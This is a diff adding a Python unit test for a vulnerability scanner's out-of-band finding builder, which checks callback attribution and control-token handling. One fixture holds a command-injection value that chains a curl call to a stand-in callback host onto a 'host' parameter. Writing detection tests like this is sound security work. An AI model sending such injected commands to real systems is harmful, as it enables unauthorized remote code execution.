@@ -57,3 +57,21 @@ def test_build_oob_findings_dedupes_per_class_keeping_highest_confidence():
     ]
     findings = build_oob_findings(probes, {"a", "b"})
     assert len(findings) == 1 and findings[0]["vuln_class"] == "SSRF"
+
+
+def test_build_oob_findings_carries_request_to_callback_attribution():
+    probe = {
+        "type": "oob_probe", "token": "abc123", "family": "rce", "param": "host",
+        "request_method": "POST", "request_url": "http://target/ping", "location": "data",
+        "injected_value": "127.0.0.1;curl http://collab/oob/rce/abc123;",
+        "response_status": 200,
+    }
+    control = {**probe, "token": "control", "control": True}
+    repeat = {**probe, "token": "def456", "control": False}
+    finding = build_oob_findings([control, probe, repeat], {"abc123", "def456"})[0]
+    assert "POST http://target/ping" in finding["rationale"]
+    assert "callback token abc123" in finding["rationale"]
+    assert "HTTP status 200" in finding["rationale"]
+    assert "Control token control received no callback" in finding["rationale"]
+    assert build_oob_findings([control, probe, repeat], {"abc123"}) == []
+    assert build_oob_findings([control, probe, repeat], {"control", "abc123", "def456"}) == []
